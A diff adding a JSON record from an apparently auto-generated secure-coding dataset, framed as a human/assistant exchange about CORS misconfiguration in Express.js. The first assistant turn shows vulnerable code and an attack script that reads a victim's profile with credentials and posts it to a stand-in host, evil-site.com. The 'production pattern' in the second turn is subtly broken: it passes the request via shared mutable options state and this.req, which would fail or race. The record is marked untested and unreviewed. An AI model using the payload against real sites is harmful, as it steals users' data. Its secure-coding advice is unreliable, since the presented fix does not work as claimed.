@@ -1,0 +1,64 @@
+{
+  "id": "v2-upgraded-20260126200447217422",
+  "metadata": {
+    "lang": "javascript",
+    "category": "broken_access_control",
+    "subcategory": "authorization",
+    "technique": "CORS misconfiguration",
+    "owasp_2021": "A01:2021-Broken Access Control",
+    "cwe": "CWE-284",
+    "severity": "HIGH",
+    "complexity": "moderate",
+    "created": "2025-01-13",
+    "validated": false,
+    "grounding_tier": "T1",
+    "grounding_source": "CVE-2023-29292",
+    "grounding_source_type": "cve_nvd",
+    "owasp_llm_2025": "LLM06: Excessive Agency",
+    "owasp_2021_original": "A01:2021-Broken Access Control",
+    "upgraded_to_v3": "2026-01-26",
+    "id_regenerated": true,
+    "original_id": "authorization-000002",
+    "source_dataset": "v2-upgraded"
+  },
+  "context": {
+    "real_world_incident": "Toyota Global Supplier Preparation Information Management System (GSPIMS) CORS Misconfiguration",
+    "impact": "Exposed 14,000+ corporate supplier records including sensitive business data; attackers could read/modify supplier information across organizational boundaries",
+    "attack_vector": "Attacker hosts malicious website that makes cross-origin requests to vulnerable API; misconfigured CORS headers allow any origin to access sensitive endpoints with credentials",
+    "business_impact": "Data breach exposing supplier contracts, pricing information, and internal communications; regulatory fines under GDPR; loss of supplier trust and competitive advantage",
+    "cve": "CVE-2023-29292",
+    "year": 2023
+  },
+  "conversations": [
+    {
+      "turn": 1,
+      "from": "human",
+      "value": "How do I enable CORS in my Express.js API? I need to allow my React frontend to access it."
+    },
+    {
+      "turn": 2,
+      "from": "assistant",
+      "value": "CORS (Cross-Origin Resource Sharing) configuration is a critical security control that's frequently misconfigured. A permissive CORS policy can allow attackers to steal data from authenticated users by making requests from malicious websites.\n\n**VULNERABLE CODE**:\n\n```javascript\nconst express = require('express');\nconst cors = require('cors');\n\nconst app = express();\n\n// DANGEROUS: Allows any origin to access the API\napp.use(cors());\n\n// Even worse: Reflects the Origin header back as allowed\napp.use((req, res, next) => {\n  res.header('Access-Control-Allow-Origin', req.headers.origin);\n  res.header('Access-Control-Allow-Credentials', 'true');\n  res.header('Access-Control-Allow-Methods', 'GET, POST, PUT, DELETE');\n  res.header('Access-Control-Allow-Headers', 'Content-Type, Authorization');\n  next();\n});\n\n// Sensitive endpoint that returns user data\napp.get('/api/user/profile', (req, res) => {\n  // Returns sensitive data to any origin!\n  const userData = getUserFromSession(req);\n  res.json(userData);\n});\n\napp.get('/api/admin/users', (req, res) => {\n  // Admin endpoint accessible cross-origin with credentials\n  res.json(getAllUsers());\n});\n\napp.listen(3000);\n```\n\n**Attack Payload**:\n```html\n<!-- Attacker's website: https://evil-site.com/steal.html -->\n<script>\n// Steal victim's data when they visit attacker's site\nfetch('https://vulnerable-api.com/api/user/profile', {\n  credentials: 'include'  // Sends victim's session cookie\n})\n.then(response => response.json())\n.then(data => {\n  // Exfiltrate stolen data to attacker server\n  fetch('https://evil-site.com/collect', {\n    method: 'POST',\n    body: JSON.stringify(data)\n  });\n});\n</script>\n```\n\n**Why This Is Dangerous**:\n- Reflecting any Origin with `Access-Control-Allow-Credentials: true` allows any website to make authenticated requests\n- Using `cors()` with no options defaults to `Access-Control-Allow-Origin: *` which blocks credentials but exposes public endpoints\n- Attackers can steal session data, PII, and perform actions as the victim\n- The `null` origin is particularly dangerous as it can be triggered from sandboxed iframes\n\n**SECURE VERSION**:\n\n```javascript\nconst express = require('express');\nconst cors = require('cors');\n\nconst app = express();\n\n// Define explicit allowlist of trusted origins\nconst allowedOrigins = [\n  'https://myapp.com',\n  'https://www.myapp.com',\n  'https://admin.myapp.com'\n];\n\n// Add development origin only in non-production\nif (process.env.NODE_ENV === 'development') {\n  allowedOrigins.push('http://localhost:3000');\n}\n\nconst corsOptions = {\n  origin: function(origin, callback) {\n    // Allow requests with no origin (mobile apps, curl, etc.)\n    // Only if explicitly needed and with additional auth checks\n    if (!origin) {\n      return callback(null, false);\n    }\n    \n    if (allowedOrigins.includes(origin)) {\n      callback(null, true);\n    } else {\n      console.warn(`Blocked CORS request from: ${origin}`);\n      callback(new Error('CORS policy violation'));\n    }\n  },\n  credentials: true,\n  methods: ['GET', 'POST', 'PUT', 'DELETE'],\n  allowedHeaders: ['Content-Type', 'Authorization'],\n  maxAge: 86400  // Cache preflight for 24 hours\n};\n\napp.use(cors(corsOptions));\n\n// Sensitive endpoint now protected\napp.get('/api/user/profile', (req, res) => {\n  const userData = getUserFromSession(req);\n  res.json(userData);\n});\n\napp.listen(3000);\n```\n\n**Key Security Controls**:\n- **Explicit origin allowlist**: Only trusted domains can make cross-origin requests; never reflect or wildcard the Origin header\n- **Environment-aware configuration**: Development origins only allowed in dev mode, preventing accidental production exposure\n- **Reject null origins**: The `null` origin can be abused through sandboxed iframes and data URIs\n- **Logging blocked requests**: Enables detection of reconnaissance or attack attempts"
+    },
+    {
+      "turn": 3,
+      "from": "human",
+      "value": "What if I have multiple subdomains and partners that need access? Managing a static list seems difficult to maintain."
+    },
+    {
+      "turn": 4,
+      "from": "assistant",
+      "value": "Managing dynamic CORS allowlists for multiple subdomains and partners requires careful implementation. You need pattern matching that's strict enough to prevent bypass attacks while being flexible enough for legitimate use cases.\n\n**PRODUCTION PATTERN**:\n\n```javascript\nconst express = require('express');\nconst cors = require('cors');\nconst winston = require('winston');\nconst rateLimit = require('express-rate-limit');\n\nconst app = express();\n\n// Structured logging for security events\nconst securityLogger = winston.createLogger({\n  level: 'info',\n  format: winston.format.json(),\n  transports: [\n    new winston.transports.File({ filename: 'security.log' })\n  ]\n});\n\n// Partner origins loaded from secure configuration\nconst getPartnerOrigins = () => {\n  // In production, load from encrypted config or secrets manager\n  return new Set([\n    'https://partner-a.com',\n    'https://api.partner-b.com',\n    'https://secure.partner-c.org'\n  ]);\n};\n\n// Strict subdomain validation - prevents bypass attacks\nconst isValidSubdomain = (origin) => {\n  // CRITICAL: Use strict regex to prevent bypasses like:\n  // - evil-myapp.com (prefix attack)\n  // - myapp.com.evil.com (suffix attack)  \n  // - myapp.com:evil.com (port confusion)\n  \n  const trustedDomains = [\n    /^https:\\/\\/([a-z0-9-]+\\.)?myapp\\.com$/,\n    /^https:\\/\\/([a-z0-9-]+\\.)?mycompany\\.io$/\n  ];\n  \n  return trustedDomains.some(pattern => pattern.test(origin));\n};\n\n// CORS validation with multiple security layers\nconst validateOrigin = (origin, req) => {\n  // Layer 1: Reject missing/null origins for credentialed requests\n  if (!origin || origin === 'null') {\n    securityLogger.warn({\n      event: 'cors_null_origin',\n      ip: req.ip,\n      userAgent: req.get('User-Agent'),\n      path: req.path\n    });\n    return false;\n  }\n  \n  // Layer 2: Check partner allowlist (exact match)\n  const partnerOrigins = getPartnerOrigins();\n  if (partnerOrigins.has(origin)) {\n    return true;\n  }\n  \n  // Layer 3: Validate subdomain pattern\n  if (isValidSubdomain(origin)) {\n    return true;\n  }\n  \n  // Layer 4: Log and reject unknown origins\n  securityLogger.warn({\n    event: 'cors_blocked',\n    origin: origin,\n    ip: req.ip,\n    userAgent: req.get('User-Agent'),\n    path: req.path,\n    timestamp: new Date().toISOString()\n  });\n  \n  return false;\n};\n\nconst corsOptions = {\n  origin: function(origin, callback) {\n    // Access request object through closure (set in middleware)\n    const req = this.req;\n    \n    if (validateOrigin(origin, req)) {\n      callback(null, true);\n    } else {\n      callback(new Error('CORS policy: Origin not allowed'));\n    }\n  },\n  credentials: true,\n  methods: ['GET', 'POST', 'PUT', 'DELETE', 'PATCH'],\n  allowedHeaders: ['Content-Type', 'Authorization', 'X-Request-ID'],\n  exposedHeaders: ['X-Request-ID', 'X-RateLimit-Remaining'],\n  maxAge: 600,  // 10 minute preflight cache\n  optionsSuccessStatus: 204\n};\n\n// Middleware to attach request to cors context\napp.use((req, res, next) => {\n  corsOptions.req = req;\n  next();\n});\n\napp.use(cors(corsOptions));\n\n// Rate limiting per origin to prevent abuse\nconst originLimiter = rateLimit({\n  windowMs: 60 * 1000,\n  max: 100,\n  keyGenerator: (req) => {\n    return req.get('Origin') || req.ip;\n  },\n  handler: (req, res) => {\n    securityLogger.warn({\n      event: 'cors_rate_limit',\n      origin: req.get('Origin'),\n      ip: req.ip\n    });\n    res.status(429).json({ error: 'Too many requests' });\n  }\n});\n\napp.use('/api/', originLimiter);\n\n// Additional security headers\napp.use((req, res, next) => {\n  // Prevent framing attacks\n  res.setHeader('X-Frame-Options', 'DENY');\n  // Prevent MIME sniffing\n  res.setHeader('X-Content-Type-Options', 'nosniff');\n  // Enable browser XSS protection\n  res.setHeader('X-XSS-Protection', '1; mode=block');\n  next();\n});\n\n// Partner-specific endpoints with additional validation\napp.get('/api/partner/data', (req, res) => {\n  const origin = req.get('Origin');\n  const partnerOrigins = getPartnerOrigins();\n  \n  // Double-check partner access at endpoint level\n  if (!partnerOrigins.has(origin)) {\n    securityLogger.error({\n      event: 'unauthorized_partner_access',\n      origin: origin,\n      ip: req.ip\n    });\n    return res.status(403).json({ error: 'Partner access required' });\n  }\n  \n  // Return partner-specific data\n  res.json({ data: 'partner-specific-content' });\n});\n\napp.listen(3000);\n```\n\n**Defense in Depth Layers**:\n\n1. **Strict Regex Validation** - Prevents origin bypass attacks:\n```javascript\n// WRONG - vulnerable to evil-myapp.com\nif (origin.includes('myapp.com')) { ... }\n\n// CORRECT - anchored regex with protocol\nconst pattern = /^https:\\/\\/([a-z0-9-]+\\.)?myapp\\.com$/;\nif (pattern.test(origin)) { ... }\n```\n\n2. **Layered Origin Checks** - Multiple validation stages:\n```javascript\n// Layer 1: Reject null/missing\n// Layer 2: Check exact partner match\n// Layer 3: Check subdomain pattern\n// Layer 4: Deny by default\n```\n\n3. **Endpoint-Level Validation** - Defense in depth:\n```javascript\n// Don't rely only on CORS - validate at the endpoint too\napp.get('/api/sensitive', (req, res) => {\n  if (!isAuthorizedOrigin(req.get('Origin'))) {\n    return res.status(403).json({ error: 'Forbidden' });\n  }\n  // Handle request\n});\n```\n\n**Additional Protections**:\n- **Secrets Manager Integration**: Load partner allowlist from AWS Secrets Manager or HashiCorp Vault, not environment variables\n- **Origin-specific rate limiting**: Prevent any single origin from overwhelming the API\n- **Security headers**: X-Frame-Options, CSP, and X-Content-Type-Options provide additional browser-level protection\n- **Audit logging**: All CORS decisions logged with origin, IP, path for incident response\n- **Preflight caching**: Short maxAge (10 min) balances performance with security updates\n- **Alert on anomalies**: Set up alerts for unusual patterns like repeated blocked origins or high volumes from new origins"
+    }
+  ],
+  "validation": {
+    "syntax_check": "not_tested",
+    "security_review": "not_reviewed",
+    "code_execution": "not_tested",
+    "encoding_check": "not_tested",
+    "duplication_check": "not_tested",
+    "reviewed_by": "automated-generator",
+    "review_date": "2025-01-13",
+    "issues": []
+  }
+}
